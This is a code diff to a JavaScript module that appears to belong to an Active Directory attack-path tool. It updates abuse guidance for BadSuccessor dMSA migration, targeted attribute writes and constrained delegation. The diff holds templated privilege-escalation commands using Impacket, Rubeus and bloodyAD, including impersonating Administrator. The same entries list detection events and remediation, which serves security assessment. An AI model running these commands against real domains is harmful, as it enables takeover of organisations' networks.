@@ -117,7 +117,7 @@ const accountOf = ({ tgtName, tgtKind }) =>
 
 // objectType tells what the target is where the graph only knows it as a container: a site, or one of
 // the certificate services objects in the Configuration partition.
-function objectType({ tgtKind, tgtName, rawDN }) {
+export function objectType({ tgtKind, tgtName, rawDN }) {
   if (tgtKind !== "Container") return tgtKind;
   const dn = rawDN || "";
   if (/^CN=[^,]+,CN=Sites,CN=Configuration,/i.test(dn)) return "Site";
@@ -648,6 +648,10 @@ function upnSwapWindows(dom, template) {
     `Whisker.exe remove /target:<victim> /deviceid:<device_id>`;
 }
 
+// A BadSuccessor edge ends at the domain for whoever can make such a link, and runs from the dMSA to
+// the account for a link that exists.
+const linkedDMSA = (srcKind, tgtKind) => srcKind === "GMSA" && tgtKind !== "Domain";
+
 // partnerDomain is where a trust edge starts: its krbtgt key signs the ticket and its accounts log in.
 const partnerDomain = ({ srcKind, srcName }) => srcKind === "Domain" ? stripDomain(srcName).toLowerCase() : "<src_domain>";
 
@@ -1072,14 +1076,17 @@ export const EDGE_INTEL = {
     category: "Privilege Escalation",
     mitre: "T1098 / T1558 (dMSA Migration Abuse, BadSuccessor)",
     summary: "From a principal: it can create a delegated managed service account (dMSA) in an OU, or rewrite an existing dMSA, while a Windows Server 2025 DC is not confirmed patched for CVE-2025-53779 and a KDS root key exists, so the dMSA can inherit any account's privileges. From a dMSA: its msDS-ManagedAccountPrecededByLink names this account and the link is honoured, so the dMSA's tickets carry this account's privileges.",
-    linuxAbuse: ({ srcSam, dom, dc }) =>
-      `# Exploit with Impacket (v0.13+):\n` +
+    linuxAbuse: ({ srcSam, srcKind, tgtKind, dom, dc }) => linkedDMSA(srcKind, tgtKind)
+      ? `# ${srcSam} is already linked to this account. Its ticket is all that is needed: see the Rubeus step on the Windows tab`
+      : `# Exploit with Impacket (v0.13+):\n` +
       `impacket-badsuccessor -action add -dmsa-name 'kad_dmsa$' -target-account '<target_sam>' -target-ou '<OU DN>' -dc-host ${dc} '${dom}/${srcSam}:<pass>'\n` +
       `# 1. as ${srcSam}@${dom}, create a dMSA in the writable OU on ${dc}\n` +
       `# 2. set msDS-ManagedAccountPrecededByLink=<target DN> and msDS-DelegatedMSAState=2\n` +
       `# 3. request a service ticket for the dMSA; its PAC carries the target's groups`,
-    windowsAbuse: ({ dom }) =>
-      `# Create a dMSA, link the target account, and request a dMSA service ticket\n` +
+    windowsAbuse: ({ srcSam, srcKind, tgtKind, dom }) => linkedDMSA(srcKind, tgtKind)
+      ? `# The link to this account is already there: ask for the dMSA's ticket, with the TGT of an account that may read its password\n` +
+        `Rubeus.exe asktgs /targetuser:${srcSam} /service:krbtgt/${dom} /dmsa /opsec /ptt /nowrap /ticket:<tgt_of_a_password_reader>`
+      : `# Create a dMSA, link the target account, and request a dMSA service ticket\n` +
       `New-ADServiceAccount -Name kad_dmsa -DNSHostName kad_dmsa.${dom} -CreateDelegatedServiceAccount -Path '<OU DN>'\n` +
       `Set-ADServiceAccount kad_dmsa -Replace @{'msDS-ManagedAccountPrecededByLink'='<target DN>';'msDS-DelegatedMSAState'=2}\n` +
       `Rubeus.exe asktgs /targetuser:kad_dmsa$ /service:krbtgt/${dom} /dmsa /opsec /ptt /nowrap /ticket:<TGT>`,
@@ -1843,8 +1850,8 @@ export const EDGE_INTEL = {
     mitre: "T1098 (Targeted Attribute Write)",
     summary: "The principal can write one or more specific attributes of the target. What that allows depends on the attribute named in the evidence (for example member, servicePrincipalName, msDS-KeyCredentialLink or gPCFileSysPath).",
     linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
-      `# Check which attribute the ACE covers (see the evidence), then for example:\n` +
-      `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} get writable --detail | grep -i '${stripDomain(tgtName)}'`,
+      `# Check which attribute the ACE covers (see the evidence), or list the attributes you can write under the target's DN:\n` +
+      `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} get writable --detail | grep -i -A 20 '${stripDomain(tgtName)}'`,
     windowsAbuse: ({ tgtName }) =>
       `# Inspect WriteProperty ACEs on the target\n` +
       `Get-DomainObjectAcl -Identity '${stripDomain(tgtName)}' -ResolveGUIDs | ? { $_.ActiveDirectoryRights -match 'WriteProperty' }`,
@@ -1858,11 +1865,11 @@ export const EDGE_INTEL = {
     mitre: "T1134 (S4U2Self / Constrained Delegation via Computer Control)",
     summary: "Full control over a non-DC computer object allows configuring msDS-AllowedToDelegateTo and TRUSTED_TO_AUTH_FOR_DELEGATION (or RBCD), impersonating Administrator against DC SPNs.",
     linuxAbuse: ({ srcSam, dom, dc }) =>
-      `# Configure Constrained Delegation on the computer and request an S4U ticket\n` +
+      `# Configure Constrained Delegation on the computer and request an S4U ticket (writing msDS-AllowedToDelegateTo also needs SeEnableDelegationPrivilege on the DC)\n` +
       `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' set object '${srcSam}' msDS-AllowedToDelegateTo -v 'ldap/${dc}'\n` +
       `impacket-getST -spn 'ldap/${dc}' -impersonate Administrator '${dom}/${srcSam}'`,
     windowsAbuse: ({ srcSam, dc }) =>
-      `# Configure Constrained Delegation or RBCD on the computer\n` +
+      `# Configure Constrained Delegation (writing msDS-AllowedToDelegateTo also needs SeEnableDelegationPrivilege on the DC) or RBCD on the computer\n` +
       `Set-ADComputer '${srcSam}' -Add @{'msDS-AllowedToDelegateTo'='ldap/${dc}'} # or RBCD: Set-ADComputer '${srcSam}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')`,
     opsec: "Modifies computer UAC/delegation attributes (Event ID 4742 / 5136) followed by S4U2Self/S4U2Proxy TGS requests (Event ID 4769).",
     remediation: "Revoke WriteDacl/WriteOwner/GenericAll/GenericWrite on computer objects from non-Tier-0 principals.",
